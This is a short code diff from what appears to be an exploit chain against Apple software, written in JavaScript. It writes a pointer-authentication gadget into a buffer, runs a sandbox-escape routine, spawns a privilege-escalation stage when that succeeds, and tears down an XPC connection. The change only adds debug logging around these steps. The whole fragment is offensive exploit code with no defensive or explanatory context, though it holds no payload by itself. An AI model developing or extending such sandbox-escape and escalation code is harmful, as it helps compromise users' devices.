@@ -6837,7 +6837,7 @@
     mpd_write64(new_func_offsets_buffer + idx * 0x8n, xpac_gadget);
     idx += 0x1n;
     mpd_evaluateScript_nowait_exit(ctx, pe_main_cfstring);
-    LOG("[MPD] pe spawned");
+    LOG("[MPD] pe_main evaluateScript fired (nowait_exit), waiting for results...");
   }
   sbx1sbx1_interval = Date.now();
   let sbx1sbx1_succeeded = sbx1sbx1();
@@ -6849,7 +6849,11 @@
     LOG(`[profiler] Sbx1 failed in ${sbx1sbx1_interval} ms`);
   }
   if (sbx1sbx1_succeeded) {
+    LOG("[SBX] sbx1sbx1 succeeded, calling spawn_pe()...");
     spawn_pe();
+    LOG("[SBX] spawn_pe() returned");
+  } else {
+    LOG("[SBX] sbx1sbx1 failed, skipping spawn_pe");
   }
   LOG("closing remaker_connection: " + remaker_connection);
   xpc_connection_cancel(remaker_connection);
